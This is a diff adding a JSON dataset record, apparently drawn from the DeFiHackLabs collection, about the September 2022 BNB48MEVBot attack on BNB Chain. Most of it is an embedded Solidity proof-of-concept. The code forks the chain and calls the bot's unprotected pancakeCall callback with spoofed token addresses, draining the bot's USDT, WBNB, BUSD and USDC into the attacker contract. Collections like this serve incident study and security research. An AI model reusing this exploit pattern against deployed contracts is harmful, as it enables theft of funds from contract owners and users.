@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20220901_bnb48mevbot",
+  "slug": "bnb48mevbot_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "BNB48MEVBot",
+  "attack_date": "2022-09-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "BNB48MEVBot - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ninterface MEVBot {\n    function pancakeCall(address sender, uint256 amount0, uint256 amount1, bytes calldata data) external;\n}\n\ncontract ContractTest is Test {\n    address public _token0;\n    address public _token1;\n    IERC20 USDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    IERC20 BUSD = IERC20(0xe9e7CEA3DedcA5984780Bafc599bD69ADd087D56);\n    IERC20 USDC = IERC20(0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d);\n    MEVBot Bot = MEVBot(0x64dD59D6C7f09dc05B472ce5CB961b6E10106E1d);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 21_297_409);\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"[Start] Attacker USDT balance before exploit\", USDT.balanceOf(address(this)), 18);\n        emit log_named_decimal_uint(\"[Start] Attacker WBNB balance before exploit\", WBNB.balanceOf(address(this)), 18);\n        emit log_named_decimal_uint(\"[Start] Attacker BUSD balance before exploit\", BUSD.balanceOf(address(this)), 18);\n        emit log_named_decimal_uint(\"[Start] Attacker USDC balance before exploit\", USDC.balanceOf(address(this)), 18);\n\n        uint256 USDTAmount = USDT.balanceOf(address(Bot));\n        uint256 WBNBAmount = WBNB.balanceOf(address(Bot));\n        uint256 BUSDAmount = BUSD.balanceOf(address(Bot));\n        uint256 USDCAmount = USDC.balanceOf(address(Bot));\n\n        (_token0, _token1) = (address(USDT), address(USDT));\n        Bot.pancakeCall(\n            address(this), USDTAmount, 0, abi.encodePacked(bytes12(0), bytes20(address(this)), bytes32(0), bytes32(0))\n        );\n        (_token0, _token1) = (address(WBNB), address(WBNB));\n        Bot.pancakeCall(\n            address(this), WBNBAmount, 0, abi.encodePacked(bytes12(0), bytes20(address(this)), bytes32(0), bytes32(0))\n        );\n        (_token0, _token1) = (address(BUSD), address(BUSD));\n        Bot.pancakeCall(\n            address(this), BUSDAmount, 0, abi.encodePacked(bytes12(0), bytes20(address(this)), bytes32(0), bytes32(0))\n        );\n        (_token0, _token1) = (address(USDC), address(USDC));\n        Bot.pancakeCall(\n            address(this), USDCAmount, 0, abi.encodePacked(bytes12(0), bytes20(address(this)), bytes32(0), bytes32(0))\n        );\n\n        emit log_named_decimal_uint(\"[End] Attacker USDT balance after exploit\", USDT.balanceOf(address(this)), 18);\n        emit log_named_decimal_uint(\"[End] Attacker WBNB balance after exploit\", WBNB.balanceOf(address(this)), 18);\n        emit log_named_decimal_uint(\"[End] Attacker BUSD balance after exploit\", BUSD.balanceOf(address(this)), 18);\n        emit log_named_decimal_uint(\"[End] Attacker USDC balance after exploit\", USDC.balanceOf(address(this)), 18);\n    }\n\n    function token0() public view returns (address) {\n        return _token0;\n    }\n\n    function token1() public view returns (address) {\n        return _token1;\n    }\n\n    function swap(uint256 amount0Out, uint256 amount1Out, address to, bytes calldata data) public {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-09/BNB48MEVBot_exp.sol",
+    "is_unlisted": true
+  }
+}
